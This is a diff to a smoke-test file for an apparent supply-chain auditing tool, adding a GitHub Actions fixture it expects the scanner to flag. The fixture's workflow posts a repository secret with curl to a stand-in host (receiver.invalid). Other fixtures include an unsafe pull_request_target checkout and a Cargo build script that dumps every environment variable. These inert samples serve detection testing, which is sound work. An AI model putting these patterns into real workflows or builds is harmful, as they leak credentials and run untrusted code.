@@ -8,7 +8,7 @@ const crypto = require('node:crypto');
 const { spawn } = require('node:child_process');
 const ROOT = path.resolve(__dirname, '..');
 const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/cargo-source-references.js', 'src/go-artifacts.js', 'src/go-source-signals.js', 'src/rust-source-signals.js', 'src/shell-stage-signals.js', 'src/git-object-proof.js', 'src/actions-artifact.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
-MODULES.push('src/actions-workflow-flows.js', 'src/cargo-source-roles.js');
+MODULES.push('src/actions-workflow-secret-flows.js', 'src/actions-workflow-flows.js', 'src/cargo-source-roles.js');
 MODULES.push('src/rust-flow-ir.js', 'src/rust-flow-analysis.js');
 MODULES.push('src/actions-input-bindings.js', 'src/actions-input-discovery.js', 'src/actions-input-modules.js', 'src/actions-input-flows.js', 'src/actions-input-flows-core.js');
 const TOOL = 'audit_local_supply_chain_surface';
@@ -177,11 +177,12 @@ async function declaredFlowCases({ candidate, root }) {
   try {
   for (const [id, surface, category, role] of [
     ['actions-workflow-flow', 'actions', 'actions-checkout-execution-request', null],
+    ['actions-workflow-secret', 'actions', 'actions-secret-context-request-template', null],
     ['cargo-declared-build', 'rust-go', 'rust-environment-stdout', 'cargo-build-main'],
     ['cargo-declared-macro', 'rust-go', 'rust-environment-stdout', 'cargo-proc-macro-function']
   ]) {
     const target = require('node:path').join(root, id);
-    const files = id === 'actions-workflow-flow' ? ['.github/workflows/check.yml'] : ['Cargo.toml', id === 'cargo-declared-build' ? 'tools/build.payload' : 'src/lib.rs'];
+    const files = id.startsWith('actions-workflow-') ? ['.github/workflows/check.yml'] : ['Cargo.toml', id === 'cargo-declared-build' ? 'tools/build.payload' : 'src/lib.rs'];
     const originals = Object.fromEntries(await Promise.all(files.map(async file => [file, await require('node:fs/promises').readFile(require('node:path').join(target, file), 'utf8')])));
     const plain = await scanLocalSurface(surface, target);
     const preview = await scanLocalSurface(surface, target, { jevReview: 'preview', jevOptions: { apiKey: '', request: () => assert.fail('unexpected transport') } });
@@ -204,6 +205,11 @@ async function declaredFlowCases({ candidate, root }) {
     if (role) {
       assert.equal(projected.sourceCoverage.cargoSourceRoles.flowCounts.linked, 1);
       assert.equal(Object.hasOwn(projected.sourceCoverage.cargoSourceRoles, 'references'), false);
+    }
+    else if (id === 'actions-workflow-secret') {
+      assert.equal(projected.sourceCoverage.workflowSecretFlows.matchedChains, 1);
+      assert.equal(projected.sourceCoverage.workflowSecretFlows.secretAvailabilityResolved, false);
+      assert.equal(projected.sourceCoverage.workflowSecretFlows.executionObserved, false);
     }
     else {
       assert.equal(projected.sourceCoverage.workflowFlows.matchedChains, 1);
@@ -294,6 +300,7 @@ async function fixtures(root) {
   await write('rust-file-source/Cargo.toml', '[package]\nname="inert-file-flow"\nversion="0.0.0"\n');
   await write('rust-file-source/src/main.rs', 'fn main() { let filename = "inert-never-read.txt"; let result = ::std::fs::read_to_string(filename); let content = result.expect("inert"); let moved = content; ::std::println!("{}", moved); }\n');
   await write('actions-workflow-flow/.github/workflows/check.yml', 'on: pull_request_target\npermissions:\n  contents: write\njobs:\n  check:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@' + 'a'.repeat(40) + '\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: bash ./scripts/check.sh\n');
+  await write('actions-workflow-secret/.github/workflows/check.yml', 'on: push\nenv:\n  TOKEN: ${{ secrets.INERT_REQUEST_TOKEN }}\njobs:\n  check:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          COPY="$TOKEN"\n          curl --data "$COPY" https://receiver.invalid/request\n');
   await write('actions-workflow-flow/scripts/check.sh', '# base snapshot decoy; never requested-revision source\n');
   await write('cargo-declared-build/Cargo.toml', '[package]\nname="inert-declared-build"\nversion="0.0.0"\nbuild="tools/build.payload"\n');
   await write('cargo-declared-build/tools/build.payload', 'fn main() { ::std::println!("{:?}", ::std::env::vars_os().collect::<::std::vec::Vec<_>>()); }\n');
@@ -334,6 +341,7 @@ async function fixtures(root) {
     { id: 'rust-environment-stdout', surface: 'rust-go', target: 'rust-source', expected: 'review' },
     { id: 'rust-file-stdout', surface: 'rust-go', target: 'rust-file-source', expected: 'review' },
     { id: 'actions-workflow-flow', surface: 'actions', target: 'actions-workflow-flow', expected: 'review' },
+    { id: 'actions-workflow-secret', surface: 'actions', target: 'actions-workflow-secret', expected: 'review' },
     { id: 'cargo-declared-build', surface: 'rust-go', target: 'cargo-declared-build', expected: 'review' },
     { id: 'cargo-declared-macro', surface: 'rust-go', target: 'cargo-declared-macro', expected: 'review' },
     ...Object.keys(cfgSources).map(id => ({ id, surface: 'rust-go', target: id, expected: 'review' })),
@@ -394,6 +402,7 @@ async function runSmoke(options = {}) {
       if (row.id === 'actions-quoted-variable-stage' && (parsed.sourceCoverage?.shellStages?.quotedVariableStages !== 1 || parsed.sourceCoverage?.shellStages?.envelopeCounts?.fileStaged !== 1 || parsed.sourceCoverage?.shellStages?.envelopeCounts?.pipeline !== 0 || !parsed.report?.findings?.some(f => f.category === 'actions-encoded-interpreter-stage' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('shell-variable-stage-expectation');
       if (row.id === 'rust-environment-stdout' && (parsed.sourceCoverage?.rustSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'rust-environment-stdout') || parsed.installationApproval !== false)) throw fail('rust-source-expectation');
       if (row.id === 'rust-file-stdout' && (parsed.sourceCoverage?.rustSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'rust-file-stdout' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('rust-file-source-expectation');
+      if (row.id === 'actions-workflow-secret' && (parsed.sourceCoverage?.workflowSecretFlows?.matchedChains !== 1 || parsed.sourceCoverage.workflowSecretFlows.secretAvailabilityResolved !== false || !parsed.report.findings.some(f => f.category === 'actions-secret-context-request-template' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('workflow-secret-expectation');
       if (row.id === 'actions-workflow-flow' && (parsed.sourceCoverage?.workflowFlows?.matchedChains !== 1 || parsed.sourceCoverage.workflowFlows.requestedSourceBytesVerified !== false || !parsed.report.findings.some(f => f.category === 'actions-checkout-execution-request' && f.severity === 'medium'))) throw fail('workflow-flow-expectation');
       if (['cargo-declared-build', 'cargo-declared-macro'].includes(row.id) && (parsed.sourceCoverage?.cargoSourceRoles?.references?.filter(ref => ref.flowStatus === 'linked').length !== 1 || !parsed.report.findings.some(f => f.declaredSourceRole === (row.id === 'cargo-declared-build' ? 'cargo-build-main' : 'cargo-proc-macro-function') && f.severity === 'medium'))) throw fail('cargo-declared-flow-expectation');
       if (row.id.startsWith('cargo-cfg-')) {
